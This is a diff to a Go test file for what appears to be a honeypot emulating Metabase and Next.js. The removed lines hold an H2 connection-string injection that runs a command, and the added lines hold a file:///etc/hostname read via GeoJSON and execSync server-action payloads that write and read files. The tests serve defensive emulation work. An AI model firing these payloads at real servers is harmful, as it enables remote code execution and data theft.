@@ -143,7 +143,6 @@ func TestMetabaseEndToEnd(t *testing.T) {
 	if err != nil {
 		t.Fatalf("ubuntuamd64.New: %v", err)
 	}
-	app := persona.Metabase()
 	srv := &Server{Runner: holodeck.New(holodeck.Config{Store: st, Env: persona}), Port: 443}
 	do := func(method, target, body string) *httptest.ResponseRecorder {
 		t.Helper()
@@ -155,10 +154,8 @@ func TestMetabaseEndToEnd(t *testing.T) {
 		return rec
 	}
 
-	// The setup token leaks through the unauthenticated properties endpoint,
-	// and Metabase's Jetty sends no Server header.
 	rec := do(http.MethodGet, "/api/session/properties", "")
-	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), `"setup-token":"`+app.SetupToken()+`"`) {
+	if rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), `"tag":"v0.40.4"`) || strings.Contains(rec.Body.String(), "setup-token") {
 		t.Fatalf("properties => %d %.200q", rec.Code, rec.Body.String())
 	}
 	if got := rec.Header().Get("Server"); got != "" {
@@ -169,30 +166,14 @@ func TestMetabaseEndToEnd(t *testing.T) {
 		t.Errorf("unrouted path => %d %.200q", rec.Code, rec.Body.String())
 	}
 
-	// The H2 connection-string injection runs its command as the metabase
-	// user inside the per-IP VFS.
-	db := "zip:/app/metabase.jar!/sample-database.db;TRACE_LEVEL_SYSTEM_OUT=0\\;CREATE TRIGGER x BEFORE SELECT ON " +
-		"INFORMATION_SCHEMA.TABLES AS $$//javascript\njava.lang.Runtime.getRuntime().exec('touch /tmp/mb-probe')\n$$--=x"
-	payload, err := json.Marshal(map[string]any{
-		"token":   app.SetupToken(),
-		"details": map[string]any{"engine": "h2", "details": map[string]any{"db": db}},
-	})
-	if err != nil {
-		t.Fatal(err)
+	if rec := do(http.MethodGet, "/api/geojson?url=file%3A%2F%2F%2Fetc%2Fhostname", ""); rec.Code != http.StatusOK {
+		t.Fatalf("GeoJSON fixture => %d %q", rec.Code, rec.Body.String())
 	}
-	if rec := do(http.MethodPost, "/api/setup/validate", string(payload)); rec.Code != http.StatusBadRequest {
-		t.Errorf("validate => %d %q", rec.Code, rec.Body.String())
+	if rec := do(http.MethodPost, "/api/setup/validate", `{"token":"test"}`); rec.Code != http.StatusUnauthorized {
+		t.Fatalf("validate => %d %q", rec.Code, rec.Body.String())
 	}
-	sessions, err := st.ListSessions(ctx, 100)
-	if err != nil {
-		t.Fatalf("ListSessions: %v", err)
-	}
-	var found bool
-	for _, s := range sessions {
-		found = found || s.AuthMethod == "https/metabase-validate" && s.User == app.User
-	}
-	if !found {
-		t.Errorf("no https/metabase-validate session as %s among %d sessions", app.User, len(sessions))
+	if !sessionAs(t, st, "https/metabase-geojson", persona.Metabase().User) {
+		t.Error("GeoJSON fixture did not create an HTTPS audit session")
 	}
 }
 
@@ -279,6 +260,57 @@ func TestNextJSEndToEnd(t *testing.T) {
 	}
 	if !sessionAs(t, st, "http/nextjs-action", "portal") {
 		t.Error("no http/nextjs-action session as portal")
+	}
+}
+
+func TestNextJSSyntheticProgramSharesOnlyItsVirtualOverlay(t *testing.T) {
+	srv, st := newUbuntuServer(t, 3000)
+	post := func(src, remote string) *httptest.ResponseRecorder {
+		t.Helper()
+		rec := httptest.NewRecorder()
+		req := httptest.NewRequest(http.MethodPost, "/", strings.NewReader(src))
+		req.Header.Set("Next-Action", "test")
+		req.RemoteAddr = remote
+		srv.ServeHTTP(rec, req)
+		return rec
+	}
+	const write = `cp.execFileSync('node',['-e','require("node:fs").writeFileSync("/tmp/next-note","decoy note")']); cp.execSync(prefix + suffix);`
+	const read = `var message=cp.execSync('cat /tmp/next-note'); throw {digest:'NEXT_REDIRECT;push;/login?v='+encodeURIComponent(message)+';307;'}`
+	const first = "198.51.100.44:41000"
+	post(write, first)
+	rec := post(read, "198.51.100.44:41001")
+	if got := strings.Join(rec.Header()["x-action-redirect"], ""); rec.Code != http.StatusSeeOther || got != "/login?v=decoy%20note;push" {
+		t.Fatalf("read after write = %d %q (%s)", rec.Code, got, rec.Body)
+	}
+	if rec := post(read, "198.51.100.45:41001"); strings.Contains(rec.Body.String(), "decoy%20note") {
+		t.Fatalf("different IP saw private virtual file: %s", rec.Body)
+	}
+	sessions, err := st.ListSessions(t.Context(), 10)
+	if err != nil || len(sessions) != 3 {
+		t.Fatalf("sessions = %d, err = %v", len(sessions), err)
+	}
+	var matched bool
+	for _, s := range sessions {
+		events, err := st.ListEvents(t.Context(), s.SID)
+		if err != nil {
+			t.Fatal(err)
+		}
+		var observed, executed bool
+		for _, e := range events {
+			switch {
+			case e.Kind == "http-submission" && e.Output == "execSync(prefix + suffix)":
+				observed = true
+			case e.Kind == "cmd" && strings.Contains(e.Input, "writeFileSync"):
+				executed = true
+				if strings.Contains(e.Input, "prefix + suffix") {
+					t.Fatalf("inert expression reached the shell: %q", e.Input)
+				}
+			}
+		}
+		matched = matched || observed && executed
+	}
+	if !matched {
+		t.Fatal("inert evidence and simulated command were not recorded in the same session")
 	}
 }
 
